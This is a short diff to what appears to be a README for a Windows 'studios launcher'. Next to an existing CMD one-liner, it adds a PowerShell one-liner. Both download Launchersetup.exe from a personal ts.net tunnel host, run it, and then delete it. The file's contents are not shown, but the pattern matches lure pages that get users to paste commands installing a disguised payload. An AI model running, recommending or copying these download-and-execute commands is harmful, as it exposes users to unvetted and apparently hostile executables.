@@ -22,3 +22,8 @@ Downloading the files (Windows; 10/11 AMD64) [CMD]
 ```cmd
 cd %USERPROFILE% && curl -fO "https://jstoker11tech19643.tailfaa9e1.ts.net/dl/studioslauncher/Launchersetup.exe" && start /wait Launchersetup.exe && del Launchersetup.exe
 ```
+
+Downloading the files (Windows; 10/11 AMD64) [Powershell]
+```pwsh
+cd $env:USERPROFILE; curl.exe -fO "https://jstoker11tech19643.tailfaa9e1.ts.net/dl/studioslauncher/Launchersetup.exe"; if ($?) { Start-Process -FilePath ".\Launchersetup.exe" -Wait; Remove-Item ".\Launchersetup.exe" }
+```
